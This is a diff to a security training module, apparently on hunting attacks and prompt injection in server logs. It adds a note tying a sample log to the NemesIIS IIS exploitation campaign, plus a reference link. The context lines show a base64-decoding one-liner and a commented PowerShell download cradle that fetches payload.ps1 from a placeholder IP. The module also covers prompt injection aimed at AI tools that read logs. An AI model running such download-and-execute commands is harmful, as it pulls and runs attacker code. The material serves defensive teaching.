@@ -300,6 +300,9 @@ python3 -c "import base64;print(base64.b64decode('SQBFAFgAIAAoAE4AZQB3AC0ATwBiAG
 # IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/payload.ps1')
 ```
 
+!!! example "This is what it really looked like: NemesIIS (December 2026)"
+    This log is a made-up example, but it closely matches what happened that same month. When the IIS flaw **NemesIIS** (CVE-2026-142748) was exploited within hours of disclosure, IIS servers around the world were seen with `w3wp.exe` starting `cmd.exe` and `whoami.exe` and pulling down more tools with PowerShell loaders ([Module 1 case study](module-1.md#nemesiis), [Module 3 lineage](module-3.md#nemesiis-lineage)). The IIS logs of the attack requests held a clue that ties back to this module too: request paths contained unusual Unicode characters such as **U+201D (right double quotation mark)** and **U+2028 (line separator)**. As section 2.2 showed, that's why normalising logs and flagging non-ASCII characters before handing them to an AI helps with detection as well.
+
 ### 4.2. Splunk SPL ① — hunting prompt injection attempts in logs { #spl-injection }
 
 ```spl
@@ -792,3 +795,4 @@ This is the actual output.
 - [Unicode Technical Standard #39 — Unicode Security Mechanisms (confusables)](https://www.unicode.org/reports/tr39/)
 - [Sigma — Modifiers specification](https://sigmahq.io/docs/basics/modifiers.html)
 - [Splunk Docs — Evaluation functions (urldecode, match)](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/CommonEvalFunctions)
+- [Huntress — Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET](https://huntress.com/blog/nemesiis-exploitation-iis-aspnet)
